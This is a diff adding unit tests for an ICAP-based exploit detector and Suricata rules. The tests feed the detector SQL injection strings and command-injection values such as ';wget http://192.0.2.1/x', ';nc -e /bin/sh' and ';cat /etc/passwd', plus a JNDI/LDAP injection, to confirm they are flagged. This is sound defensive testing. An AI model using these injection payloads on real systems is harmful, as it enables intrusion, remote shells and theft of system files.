@@ -22,6 +22,7 @@ REPO_ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(REPO_ROOT / "daemon" / "karamazov-avd"))
 
 import file_heuristics  # noqa: E402
+import icap_server  # noqa: E402
 from file_heuristics import unpack  # noqa: E402
 from icap_server import KaramazovICAPServer, _decode_content, detect_reqmod_exploit  # noqa: E402
 from scanner import _EICAR_BYTES, PipelineScanner  # noqa: E402
@@ -48,6 +49,25 @@ class TestLongCharacterReferences(unittest.TestCase):
     def test_leading_zeros_are_still_decoded(self) -> None:
         self.assertEqual(detect_reqmod_exploit(GET, b"&#" + b"0" * 5000 + b"36;{jndi:ldap://203.0.113.5/a}"),
                          "reqmod_jndi_injection")
+
+
+class TestOrdinaryRequests(unittest.TestCase):
+    """Words of an attack are also English and names of fields."""
+
+    def test_ordinary_text_passes(self) -> None:
+        for line, header, body in ((b"/v1/items?fields=name|id", b"", b""), (b"/get?langpair=en|id", b"", b""), (b"/", b"Cookie: cols=name|id|price\r\n", b""),
+                                   (b"/", b"Cookie: a=1; id; b=2\r\n", b""), (b"/c", b"", b"text=I+have+a+dog%3B+cat+comes+next+week"),
+                                   (b"/s?q=western+union+select+branch", b"", b""), (b"/c", b"", b"text=call+sleep(5)+in+a+loop")):
+            with self.subTest(line=line, header=header, body=body):
+                self.assertIsNone(detect_reqmod_exploit(b"GET " + line + b" HTTP/1.1\r\nHost: a.example\r\n" + header + b"\r\n", body))
+
+    def test_attacks_are_still_seen(self) -> None:
+        for query in (b"id=1%20union%20select%201,2", b"id=1/**/union/**/select/**/a,b/**/from/**/t", b"id=1+union+all+select+null,user()", b"id=1+union+select+name,pass+from+users",
+                      b"id=1+and+sleep(5)", b"id=1-sleep(5)", b"id=1%2bsleep(5)", b"h=a;cat+/etc/passwd", b"h=a;wget+http://192.0.2.1/x", b"h=a;curl+192.0.2.1/x", b"h=a;nc+-e+/bin/sh",
+                      b"h=192.0.2.1|id", b"h=a%26%26/bin/sh", b"h=a;id", b"h=a;id;", b"h=a|whoami", b"h=a;cat$IFS/etc/passwd", b"h=a;echo+eA==|base64+-d|sh"):
+            with self.subTest(query=query):
+                expected = "reqmod_sqli" if query.startswith(b"id=") else "reqmod_cmd_injection"
+                self.assertEqual(detect_reqmod_exploit(b"GET /?" + query + b" HTTP/1.1\r\nHost: a.example\r\n\r\n"), expected)
 
 
 class TestScanShortcuts(unittest.TestCase):
@@ -164,6 +184,28 @@ class TestEncodedDownloads(unittest.TestCase):
         self.assertIn("request_header_replace Accept-Encoding gzip\n", conf)
 
 
+class TestPiecesOfFiles(unittest.TestCase):
+    """A download in pieces: no piece shows what the whole is."""
+
+    def test_the_proxy_asks_for_whole_files(self) -> None:
+        text = (REPO_ROOT / "opnsense-plugin/src/opnsense/service/templates/OPNsense/Karamazov/karamazov-squid-icap.conf").read_text(encoding="utf-8")
+        for name in ("Range", "If-Range", "Request-Range"):
+            self.assertIn(f"request_header_access {name} deny karamazov_icap_clients\n", text)
+
+    def test_a_piece_is_refused_as_unscanned(self) -> None:
+        sent: list[dict] = []
+        server = KaramazovICAPServer(port=0, enforcer_sender=sent.append)
+        self.addCleanup(server.shutdown)
+        for status, refused in ((b"206 Partial Content", True), (b"200 OK", False), (b"404 Not Found", False)):
+            message = icap_server._ICAPMessage(
+                method="RESPMOD", uri="/", version="ICAP/1.0", headers={"x-client-ip": "192.0.2.9", "allow": "204"},
+                req_hdr=b"GET /a.txt HTTP/1.1\r\nHost: a.example\r\n\r\n", res_hdr=b"HTTP/1.1 " + status + b"\r\n\r\n", body=bytearray(b"words"), body_kind="res-body")
+            answer = server._judge_respmod(message)
+            self.assertEqual(answer is not None, refused, status)
+            self.assertIn(b"only a part of a file" if refused else b"", answer or b"")
+        self.assertEqual(sent, [])
+
+
 class TestReverseShellRule(unittest.TestCase):
     """The rule matched /bin/sh next to dup2, ptrace or LD_PRELOAD, which tar, vim, nano and gpg contain."""
 
@@ -211,6 +253,20 @@ class TestOwnSuricataRules(unittest.TestCase):
         for rule in (line for line in text.splitlines() if line and not line.startswith("#")):
             for value in re.findall(r'"((?:\\.|[^"\\])*)"', rule):
                 self.assertNotRegex(value, r"(?<!\\);", rule[:120])
+
+    def test_every_format_that_is_taken_apart_is_stored(self) -> None:
+        text = (REPO_ROOT / "daemon" / "rules" / "suricata" / "karamazov-custom.rules").read_text(encoding="utf-8")
+        rules = [line for line in text.splitlines() if "filestore:" in line and not line.startswith("#")]
+        for content in ("{|5c|rt", "|1f 8b", "BZh", "|fd|7zXZ|00|", "ustar", "7z|bc af 27 1c|", "Rar!|1a 07|", "MSCF", "|e4 52 5c 7b", "CD001", '".iso"', '".ps1"', '".hta"', "%PDF-"):
+            self.assertTrue(any(content in rule for rule in rules), content)
+        for rule in rules:  # storing a file is no evidence against anyone
+            if "policy-violation" in rule:
+                self.assertIn("priority:3;", rule)
+
+    def test_reverse_lookups_of_ipv6_are_no_tunnel(self) -> None:
+        text = (REPO_ROOT / "daemon" / "rules" / "suricata" / "karamazov-custom.rules").read_text(encoding="utf-8")
+        rule = next(line for line in text.splitlines() if "sid:9100011;" in line)
+        self.assertRegex(rule, r'dns\.query;[^"]*content:!"\.ip6\.arpa"; nocase; endswith;')
 
 
 if __name__ == "__main__":
